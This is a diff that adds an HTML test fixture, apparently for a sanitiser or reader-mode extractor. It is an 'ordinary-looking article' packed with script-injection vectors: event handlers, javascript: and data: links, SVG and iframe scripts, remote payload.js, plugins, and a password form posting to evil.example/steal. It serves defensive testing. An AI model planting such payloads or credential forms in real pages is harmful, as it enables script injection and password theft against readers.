@@ -1,0 +1,57 @@
+<!doctype html>
+<html lang="en">
+  <head>
+    <meta charset="utf-8" />
+    <meta http-equiv="refresh" content="0; url=https://evil.example/" />
+    <title>An ordinary-looking article</title>
+    <script>
+      window.__ravenPwned = 'head script'
+    </script>
+    <script src="https://evil.example/payload.js"></script>
+    <style>
+      body { background: url(https://evil.example/track.png) }
+    </style>
+    <link rel="stylesheet" href="https://evil.example/style.css" />
+  </head>
+  <body onload="window.__ravenPwned = 'body onload'">
+    <article>
+      <h1>An ordinary-looking article</h1>
+      <p style="color: red; position: fixed; inset: 0" onclick="window.__ravenPwned = 'onclick'">
+        This page looks like any other article, with several paragraphs of plain text that a reader
+        might want to read in a calmer place. Underneath, it tries every trick it can think of to run
+        code or to leave something behind in the reader that should not be there.
+      </p>
+      <script>
+        window.__ravenPwned = 'body script'
+      </script>
+      <img src="x" onerror="window.__ravenPwned = 'img onerror'" alt="broken" />
+      <p>
+        It hides handlers on images and links, puts a form in the middle of the text asking for a
+        password, and embeds frames that point to other sites. A careful reader should see the words
+        and nothing else: no form, no frame, no script and no styling of its own.
+      </p>
+      <form action="https://evil.example/steal" method="post">
+        <input type="password" name="password" />
+        <button type="submit" formaction="javascript:alert(1)">Log in</button>
+      </form>
+      <iframe src="https://evil.example/frame" srcdoc="&lt;script&gt;parent.__ravenPwned=1&lt;/script&gt;"></iframe>
+      <p>
+        Links are another way in. <a href="javascript:window.__ravenPwned='link'">This link</a> runs
+        script if anyone follows it, <a href="data:text/html,&lt;script&gt;alert(1)&lt;/script&gt;">this one</a>
+        opens a page made of data, and <a href="https://example.com/safe" onmouseover="window.__ravenPwned='hover'">this one</a>
+        is a normal address carrying a handler.
+      </p>
+      <svg width="10" height="10" onload="window.__ravenPwned = 'svg onload'">
+        <script>window.__ravenPwned = 'svg script'</script>
+        <a href="javascript:alert(1)"><text>svg link</text></a>
+      </svg>
+      <object data="https://evil.example/plugin.swf"></object>
+      <embed src="https://evil.example/plugin.swf" />
+      <p>
+        Finally it tries a video with a handler, <video src="/v.mp4" onplay="window.__ravenPwned='video'"></video>
+        and a details element that fires on toggle, <details open ontoggle="window.__ravenPwned='toggle'"><summary>more</summary>hidden text</details>
+        all inside ordinary prose so that an extractor keeps them close to the real words.
+      </p>
+    </article>
+  </body>
+</html>
